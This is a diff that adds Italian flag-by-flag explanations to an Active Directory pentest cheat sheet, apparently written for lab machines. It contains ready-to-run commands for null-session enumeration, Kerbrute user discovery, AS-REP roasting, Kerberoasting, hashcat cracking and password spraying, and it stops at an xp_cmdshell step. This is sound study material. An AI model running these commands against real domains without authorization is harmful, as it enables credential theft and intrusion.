@@ -141,24 +141,40 @@ sudo nmap -sU -p 53,88,123,161,389 -Pn -oN scans/udp.nmap $IP
 # --- SMB / SAMBA (Porta 445 / 139) ---
 # 1. Verifica versione OS, nome dominio e firma SMB
 #> Primo contatto: senza credenziali ottieni già nome del dominio, build OS e se il signing SMB è richiesto
+#- netexec smb : modulo SMB di NetExec (ex CrackMapExec)
+#- $IP : host bersaglio
+#- -u '' : username vuoto (sessione nulla)
+#- -p '' : password vuota
 netexec smb $IP -u '' -p ''
 
 # 2. Elenco share accessibili senza credenziali (Null/Guest Session)
 #> La null session spesso passa anche quando guest è disabilitato: prova sempre entrambi i tool
+#- -u '' -p '' : credenziali nulle (sessione anonima)
+#- --shares : elenca le share e i permessi di lettura/scrittura
+#- smbclient -L //$IP -N : seconda opinione; -L elenca le share, -N senza password
 netexec smb $IP -u '' -p '' --shares
 smbclient -L //$IP -N
 
 # 3. Download ricorsivo di tutti i file da una share aperta
 #> Scarica tutto in blocco una share leggibile: cerca credenziali nei file di config o backup trovati
+#- -N : sessione anonima senza password
+#- -c "..." : esegue i comandi indicati non interattivamente
+#- prompt OFF / recurse ON / mget * : niente conferme, entra nelle sottocartelle, scarica tutto
 smbclient //$IP/share -N -c "prompt OFF; recurse ON; mget *"
 
 # --- RPC & NULL SESSION (Porta 135 / 445) ---
 # Connessione rpcclient anonima per enumerare utenti e gruppi:
 #> MS-RPC spesso permette enumerazione anonima anche quando SMB la nega: ricavi utenti e gruppi del dominio
+#- rpcclient : client MS-RPC della suite Samba
+#- -U "" : username vuoto
+#- -N : nessuna password (sessione nulla)
+#- -c "enumdomusers; querydominfo; enumdomgroups" : esegue questi comandi RPC (utenti, info dominio, gruppi)
 rpcclient -U "" -N $IP -c "enumdomusers; querydominfo; enumdomgroups"
 
 # Lookup dei SID per verificare alias e nomi account:
 #> Conferma se un nome utente esiste davvero (es. Administrator rinominato) tramite risoluzione SID
+#- -U "" -N : sessione nulla
+#- -c "lookupnames ..." : risolve i nomi indicati nel loro SID (conferma se esistono)
 rpcclient -U "" -N $IP -c "lookupnames Administrator; lookupnames Guest"
 ```
 
@@ -166,14 +182,30 @@ rpcclient -U "" -N $IP -c "lookupnames Administrator; lookupnames Guest"
 # --- KERBEROS PRE-AUTH (Porta 88) ---
 # 1. Enumerazione rapida utenti validi senza password con Kerbrute
 #> Senza alcuna credenziale, Kerberos ti dice se uno username esiste nel dominio: costruisci la lista utenti per i passi successivi
+#- kerbrute userenum : verifica quali username esistono via Kerberos (pre-auth)
+#- -d $DOMAIN : dominio Active Directory
+#- --dc $IP : IP del Domain Controller da interrogare
+#- <wordlist> : lista di username da provare
+#- -o scans/valid_users.txt : salva gli utenti validi trovati
 kerbrute userenum -d $DOMAIN --dc $IP /usr/share/seclists/Usernames/top-usernames-shortlist.txt -o scans/valid_users.txt
 
 # 2. AS-REP Roasting (Richiesta ticket TGT per account con DONT_REQ_PREAUTH)
 #> Gli utenti senza pre-auth regalano un hash craccabile senza fornire alcuna credenziale: prova sempre su una lista utenti valida
+#- impacket-GetNPUsers $DOMAIN/ : cerca account senza pre-autenticazione Kerberos
+#- -usersfile scans/valid_users.txt : lista di utenti da testare
+#- -dc-ip $IP : IP del Domain Controller
+#- -no-pass : non serve password (è il punto dell'AS-REP roast)
+#- -format hashcat : formato hash pronto per hashcat
+#- -o scans/asrep_hashes.txt : salva gli hash ottenuti
 impacket-GetNPUsers $DOMAIN/ -usersfile scans/valid_users.txt -dc-ip $IP -no-pass -format hashcat -o scans/asrep_hashes.txt
 
 # 3. Cracking Hashcat per hash AS-REP ($krb5asrep$23$)
 #> Cracca offline l'hash AS-REP ottenuto: se la password dell'utente è debole, ottieni credenziali di dominio valide
+#- hashcat : cracker di password GPU-accelerato
+#- -m 18200 : modalità hash AS-REP ($krb5asrep$23$)
+#- <hashfile> <wordlist> : file con gli hash e dizionario (rockyou)
+#- -r best66.rule : applica regole di mutazione alle parole del dizionario
+#- -O : ottimizzazione kernel (più veloce, limite lunghezza password)
 hashcat -m 18200 scans/asrep_hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt -r /usr/share/hashcat/rules/best66.rule -O
 ```
 
@@ -181,14 +213,28 @@ hashcat -m 18200 scans/asrep_hashes.txt /usr/share/seclists/Passwords/Leaked-Dat
 # --- LDAP ENUMERATION (Porta 389 / 636) ---
 # 1. Dump delle informazioni base di Active Directory
 #> Ricava il base DN del dominio, necessario per ogni query LDAP successiva
+#- ldapsearch : client LDAP a riga di comando
+#- -x : autenticazione semplice (qui anonima)
+#- -H ldap://$IP : URL del server LDAP
+#- -s base : scope della ricerca limitato all'entry base (il rootDSE)
+#- namingcontexts : attributo richiesto (rivela il base DN del dominio)
 ldapsearch -x -H ldap://$IP -s base namingcontexts
 
 # 2. Ricerca di descrizioni utente contenenti credenziali (es. 'password', 'pwd', 'init')
 #> Gli admin lasciano spesso password temporanee nel campo "descrizione" di un utente: controllo rapido che ripaga
+#- -b "DC=target,DC=htb" : base DN da cui cercare
+#- "(description=*)" : filtro LDAP (utenti con un campo descrizione valorizzato)
+#- description sAMAccountName : attributi da restituire
+#- | grep -E '...' : filtra l'output mostrando solo descrizione e username
 ldapsearch -x -H ldap://$IP -b "DC=target,DC=htb" "(description=*)" description sAMAccountName | grep -E 'description|sAMAccountName'
 
 # 3. Dump completo con credenziali note tramite windapsearch
 #> Con credenziali valide, estrae un quadro completo del dominio (utenti, gruppi, computer) in un comando
+#- windapsearch : enumeratore LDAP/AD ad alto livello
+#- -d $DOMAIN -u $USER -p $PASS : dominio e credenziali valide
+#- --dc $IP : Domain Controller
+#- -U : enumera tutti gli utenti del dominio
+#- -m : enumera i membri dei gruppi
 windapsearch -d $DOMAIN -u $USER -p $PASS --dc $IP -U -m
 ```
 
@@ -202,14 +248,23 @@ Spesso le share SMB anonime contengono binari interni `.exe`, file di configuraz
 ```bash
 # 1. Ispeziona e scarica file eseguibili dalla share
 #> I binari interni nelle share anonime nascondono spesso credenziali o logica da reversare: scaricali
+#- smbclient //$IP/support -N : connessione anonima (-N) alla share 'support'
+#- -c "get UserInfo.exe files/UserInfo.exe" : scarica il file remoto nel percorso locale indicato
 smbclient //$IP/support -N -c "get UserInfo.exe files/UserInfo.exe"
 
 # 2. Decompilazione del binario .NET da riga di comando Linux con ilspycmd
 #> Trasforma l'eseguibile .NET in C# leggibile: da lì leggi password hardcoded, chiavi XOR e connessioni
+#- ilspycmd : decompilatore .NET (ILSpy) da riga di comando
+#- files/UserInfo.exe : assembly .NET da decompilare
+#- > files/UserInfo_decompiled.cs : reindirizza il C# prodotto in un file
 ilspycmd files/UserInfo.exe > files/UserInfo_decompiled.cs
 
 # 3. Cerca chiavi di cifratura, algoritmi XOR, credenziali hardcoded o query LDAP
 #> Scorri il codice decompilato a caccia di segreti: password, stringhe di connessione LDAP, chiavi
+#- grep -r : ricerca ricorsiva nei file
+#- -n : mostra il numero di riga
+#- -w : parola intera
+#- -i : case-insensitive
 grep -rnwi "password" files/UserInfo_decompiled.cs
 grep -rnwi "ldap" files/UserInfo_decompiled.cs
 ```
@@ -224,10 +279,19 @@ Se possiedi credenziali di un utente qualsiasi di dominio, richiedi i ticket TGS
 ```bash
 # 1. Estrazione degli hash TGS Kerberoastable
 #> Con un qualunque utente di dominio richiedi i ticket degli account di servizio: ne esci con hash craccabili offline
+#- impacket-GetUserSPNs $DOMAIN/$USER:$PASS : cerca gli account con SPN (account di servizio)
+#- -dc-ip $IP : IP del Domain Controller
+#- -request : richiede effettivamente i ticket TGS (non solo la lista)
+#- -format hashcat : formato hash pronto per hashcat
+#- -o scans/tgs_hashes.txt : salva gli hash ottenuti
 impacket-GetUserSPNs $DOMAIN/$USER:$PASS -dc-ip $IP -request -format hashcat -o scans/tgs_hashes.txt
 
 # 2. Cracking Hashcat per hash TGS ($krb5tgs$23$)
 #> Gli account di servizio usano spesso password deboli: craccale offline (silenzioso, nessun traffico verso il DC)
+#- -m 13100 : modalità hash TGS Kerberoast ($krb5tgs$23$)
+#- <hashfile> <wordlist> : file hash e dizionario
+#- -r best66.rule : regole di mutazione
+#- -O : ottimizzazione kernel (più veloce)
 hashcat -m 13100 scans/tgs_hashes.txt /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt -r /usr/share/hashcat/rules/best66.rule -O
 ```
 
@@ -238,10 +302,16 @@ Verifica una singola password su tutti gli utenti individuati (evita il lockout 
 ```bash
 # Spraying sicuro via SMB
 #> Una sola password comune su tutti gli utenti validi: trova il riuso senza scattare i lockout del brute force
+#- netexec smb $IP : modulo SMB di NetExec sul bersaglio
+#- -u scans/valid_users.txt : file con la lista utenti (una sola password → no lockout)
+#- -p 'Welcome2026!' : la singola password da spruzzare
+#- --continue-on-success : non si ferma al primo successo, prova tutti gli utenti
 netexec smb $IP -u scans/valid_users.txt -p 'Welcome2026!' --continue-on-success
 
 # Spraying via WinRM
 #> Stesso spraying ma verifica l'accesso WinRM: un [+] qui significa shell evil-winrm diretta
+#- netexec winrm $IP : stesso spraying ma sul servizio WinRM (porta 5985)
+#- -u/-p/--continue-on-success : come sopra; un [+] = accesso WinRM diretto
 netexec winrm $IP -u scans/valid_users.txt -p 'Welcome2026!' --continue-on-success
 ```
 
@@ -252,6 +322,8 @@ netexec winrm $IP -u scans/valid_users.txt -p 'Welcome2026!' --continue-on-succe
 ```bash
 # 1. Connessione al database MSSQL
 #> Entra nell'istanza MSSQL con le credenziali trovate; -windows-auth per login di dominio invece che SQL
+#- impacket-mssqlclient $USER:$PASS@$IP : client MSSQL, credenziali@host
+#- -windows-auth : usa l'autenticazione Windows/di dominio invece del login SQL nativo
 impacket-mssqlclient $USER:$PASS@$IP -windows-auth
 
 # 2. Abilitazione ed esecuzione comandi di sistema in xp_cmdshell:
